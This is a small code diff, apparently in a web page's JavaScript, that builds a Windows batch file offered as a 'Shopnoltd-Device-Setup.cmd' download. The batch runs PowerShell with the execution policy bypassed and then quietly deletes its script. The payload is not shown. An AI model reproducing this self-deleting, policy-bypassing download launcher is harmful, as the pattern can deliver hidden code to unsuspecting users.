@@ -109,7 +109,7 @@ data:
           "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"%script%\"",
           "del /f /q \"%script%\" >nul 2>&1",
           "endlocal"
-        ].join('\\r\\n');
+        ].join('\r\n');
         const blob=new Blob([commandSource],{type:'application/x-msdos-program'});
         const url=URL.createObjectURL(blob);
         const downloadSetup=()=>{const link=document.createElement('a');link.href=url;link.download='Shopnoltd-Device-Setup.cmd';document.body.appendChild(link);link.click();link.remove()};
